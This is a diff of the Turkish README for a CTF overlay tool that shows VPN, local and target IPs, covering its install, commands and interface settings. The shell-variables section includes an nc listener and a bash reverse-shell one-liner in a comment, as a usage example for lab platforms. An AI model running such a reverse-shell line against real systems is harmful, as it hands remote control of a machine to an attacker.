@@ -1,6 +1,10 @@
 # 🎯 CTF VPN Monitor
 
-Ekranın üstünde her zaman görünen, VPN ve hedef IP bilgilerinizi gösteren overlay aracı.
+Ekranın üstünde her zaman görünen, VPN, yerel ağ ve hedef IP bilgilerinizi gösteren overlay aracı.
+
+```
+● VPN: 10.10.14.5 │ ■ Local: 192.168.1.100 │ ▸ Target: 10.10.11.202
+```
 
 ## ⚡ Tek Komutla Kurulum
 
@@ -8,146 +12,114 @@ Ekranın üstünde her zaman görünen, VPN ve hedef IP bilgilerinizi gösteren 
 curl -sSL https://raw.githubusercontent.com/doganersrm/ctf_monitor/main/install.sh | bash
 ```
 
-Debian, Ubuntu veya Kali masaüstünde normal kullanıcı olarak çalıştırın; eksik paketler için `sudo` yetkisi gerekir. Kurulum, masaüstü oturumu açıksa overlay'i başlatır ve sonraki oturumlarda otomatik açılmasını ayarlar. SSH gibi grafik oturumu olmayan ortamlarda ilk masaüstü girişinde açılır. Komut bulunamazsa yeni terminal açın veya `~/.local/bin/ctfmon` kullanın.
+Masaüstünde normal kullanıcı olarak çalıştırın. Eksik paketler için `sudo` gerekir. Debian/Ubuntu/Kali (apt), Fedora (dnf), Arch (pacman) ve openSUSE (zypper) desteklenir.
 
-Veya manuel:
+Kurulum, masaüstü oturumu açıksa overlay'i başlatır ve sonraki oturumlarda otomatik açılmasını ayarlar. SSH gibi grafik oturumu olmayan ortamlarda ilk masaüstü girişinde açılır. Komut bulunamazsa yeni terminal açın veya `~/.local/bin/ctfmon` kullanın.
+
+Veya repoyu klonlayarak:
 
 ```bash
-wget https://raw.githubusercontent.com/doganersrm/ctf_monitor/main/install.sh
-chmod +x install.sh
-./install.sh
+git clone https://github.com/doganersrm/ctf_monitor
+cd ctf_monitor
+bash install.sh
 ```
+
+Belirli bir sürümden kurmak için: `CTFMON_REF=v2.0.0 bash install.sh`
 
 ## 🚀 Kullanım
 
 ```bash
-# Yeni terminal aç veya:
-source ~/.bashrc  # veya source ~/.zshrc
-
-# Overlay'i başlat
-ctfmon start
-
-# Hedef IP ayarla
-ctfmon target -u 10.10.11.202
-
-# Durum göster
-ctfmon status
-
-# Durdur
-ctfmon stop
-
-# Güncelle
-ctfmon update
-
-# Kaldır
-ctfmon uninstall
+ctfmon start                    # Overlay'i başlat
+ctfmon target -u 10.10.11.202   # Hedef IP ayarla (çalışan overlay anında güncellenir)
+ctfmon target                   # Mevcut hedefi yazdır
+ctfmon target --clear           # Hedefi temizle
+ctfmon status                   # Durum göster
+ctfmon stop                     # Durdur
+ctfmon update                   # Yeni sürüm varsa güncelle (--force ile zorla)
+ctfmon uninstall                # Kaldır
 ```
 
-## 📸 Görünüm
+### Shell değişkenleri
 
-Ekranın üst ortasında:
+```bash
+eval "$(ctfmon env)"
+# $LHOST    → VPN IP'niz
+# $LOCAL_IP → yerel IP'niz
+# $TARGET / $IP → hedef IP
+
+nmap -sC -sV $IP
+nc -lvnp 4444   # reverse shell: bash -i >& /dev/tcp/$LHOST/4444 0>&1
 ```
-● VPN: 10.10.14.5 │ ■ Local: 192.168.1.100 │ ▸ Target: 10.10.11.202
+
+### Arayüz seçimi
+
+VPN arayüzü otomatik algılanır: önce `tun*`, sonra `tap*`, `wg*` (WireGuard) ve `ppp*`. Yerel IP için VPN dışı varsayılan rota arayüzü kullanılır; Docker/bridge gibi sanal arayüzler atlanır. Gerekirse sabitleyebilirsiniz:
+
+```bash
+ctfmon iface vpn tun1       # örn. ikinci VPN bağlantısı
+ctfmon iface local wlp2s0
+ctfmon iface vpn auto       # tekrar otomatiğe al
 ```
-
-## 🎨 Özellikler
-
-- ✅ **Her zaman üstte** - Diğer pencerelerin üzerinde
-- ✅ **Şeffaf arka plan** - Görüşü engellemez
-- ✅ **Otomatik güncelleme** - 5 saniyede bir
-- ✅ **Tek tıkla kopyalama** - VPN, Local veya Target IP alanına sol tıklayın; sağ tık menüsü de kullanılabilir
-- ✅ **Kolay kurulum** - Tek komut
-- ✅ **Kolay güncelleme** - `ctfmon update`
 
 ## 🖱️ Fare İşlemleri
 
-- **Sol Tık**: VPN, Local veya Target alanındaki mevcut IP'yi panoya kopyala
-- **Sağ Tık**: Menü
-  - 📋 IP'leri kopyala
-  - ⚙️ Hedef IP ayarla
-  - 🗑️ Hedef IP temizle
-  - 🔄 Yenile
-  - 📍 Pozisyonu düzelt
-  - ❌ Çıkış
+- **Sol tık**: VPN, Local veya Target alanındaki IP'yi panoya kopyala
+- **Sağ tık**: Menü (IP kopyala, hedef ayarla/temizle, yenile, pozisyonu düzelt, çıkış)
+
+## 🎨 Özellikler
+
+- ✅ **Her zaman üstte**, şeffaf arka plan
+- ✅ **Otomatik güncelleme**: 5 saniyede bir; `ctfmon target` değişiklikleri anında yansır
+- ✅ **Tek tıkla kopyalama**
+- ✅ **IPv4 / IPv6 doğrulaması**: geçersiz hedef kaydedilmez
+- ✅ **Wayland**: XWayland üzerinden çalışır (GTK3 Wayland'de pencere konumlandıramadığı için)
+- ✅ **Kolay güncelleme**: `ctfmon update` sürüm kontrolü yapar
 
 ## 📦 Gereksinimler
 
 Otomatik kurulur:
-- Python 3
-- python3-gi (GTK3)
-- xclip (kopyalama için)
-- libnotify-bin (bildirimler için)
+- Python 3.7+
+- PyGObject + GTK3 (`python3-gi`, `gir1.2-gtk-3.0`)
+- libnotify (`notify-send`, opsiyonel: bildirimler için)
 
 ## 🔧 Sorun Giderme
 
 ```bash
-# Log kontrol
-cat ~/.ctf-vpn-monitor/ctf_vpn_monitor.log
-
-# Yeniden başlat
-ctfmon restart
-
-# Durum kontrol
-ctfmon status
+cat ~/.ctf-vpn-monitor/ctf_vpn_monitor.log   # Log
+ctfmon restart                                # Yeniden başlat
+ctfmon status                                 # Durum
 ```
+
+- **Overlay görünmüyor (Wayland)**: XWayland kurulu olmalı. Saf X11 ile denemek için `GDK_BACKEND=x11 ctfmon restart`.
+- **Local IP yanlış**: `ctfmon iface local <arayüz>` ile sabitleyin (`ip -br addr` arayüzleri listeler).
 
 ## 🗂️ Dosya Konumları
 
-- Program: `~/.ctf-vpn-monitor/`
-- Config: `~/.ctf_vpn_config.json`
-- Binary: `~/.local/bin/ctfmon`
-- Log: `~/.ctf-vpn-monitor/ctf_vpn_monitor.log`
+| Ne | Nerede |
+|----|--------|
+| Program | `~/.ctf-vpn-monitor/` |
+| Komut | `~/.local/bin/ctfmon` (programa symlink) |
+| Config | `~/.ctf_vpn_config.json` |
+| Log | `~/.ctf-vpn-monitor/ctf_vpn_monitor.log` |
+| Otomatik başlatma | `~/.config/autostart/ctf-vpn-monitor.desktop` |
 
-## 🎯 Örnek Workflow
+`ctfmon uninstall` bunların hepsini ve kurulumun `.bashrc`/`.zshrc`'ye eklediği PATH satırını kaldırır.
 
-```bash
-# 1. Kurulum
-curl -sSL https://raw.githubusercontent.com/doganersrm/ctf_monitor/main/install.sh | bash
-source ~/.bashrc
+## 🛠️ Geliştirme
 
-# 2. Overlay başlat
-ctfmon start
-
-# 3. VPN'e bağlan
-sudo openvpn lab.ovpn
-
-# 4. Hedef ayarla
-ctfmon target -u 10.10.11.202
-
-# 5. Çalış!
-# IP'ler ekranın üstünde görünüyor
-# Sol tık: tıklanan IP'yi kopyala
-# Sağ tık: IP kopyala
+```
+src/ctfmon_core.py      IP tespiti, config, doğrulama (GTK'sız, test edilebilir)
+src/ctf_vpn_overlay.py  GTK3 overlay
+src/ctfmon              CLI
+install.sh              Kurulum (yerelden ya da GitHub'dan)
+test.sh                 Tüm testler
 ```
 
-## 📝 Komutlar
-
-| Komut | Açıklama |
-|-------|----------|
-| `ctfmon start` | Overlay'i başlat |
-| `ctfmon stop` | Overlay'i durdur |
-| `ctfmon restart` | Yeniden başlat |
-| `ctfmon target -u IP` | Hedef IP ayarla |
-| `ctfmon target --clear` | Hedef IP temizle |
-| `ctfmon status` | Durum göster |
-| `ctfmon update` | Güncelle |
-| `ctfmon uninstall` | Kaldır |
-
-## 🔄 Güncelleme
-
 ```bash
-ctfmon update
+bash test.sh   # sözdizimi, shellcheck, birim testleri, CLI, kurulum/kaldırma, Xvfb duman testi
 ```
 
-## 🗑️ Kaldırma
-
-```bash
-ctfmon uninstall
-```
-
-## 📱 Sistem Başlangıcında Çalıştırma
-
-Kurulum `~/.config/autostart/ctf-vpn-monitor.desktop` dosyasını otomatik oluşturur. `ctfmon uninstall` dosyayı kaldırır.
+Testler gerçek `$HOME`'a dokunmaz. CI her push ve PR'da aynı testleri çalıştırır. Sürüm çıkarırken `VERSION` dosyasını artırın; `ctfmon update` buna bakar.
 
 ## 🤝 Katkıda Bulunma
 
@@ -157,11 +129,8 @@ Pull request'ler kabul edilir!
 
 MIT
 
-## 👨‍💻 Geliştirici
+---
 
 CTF için geliştirildi. Hack The Box, TryHackMe ve benzeri platformlar için idealdir.
 
----
-
 **Not**: Root olarak çalıştırmayın! Normal kullanıcı yeterlidir.
-
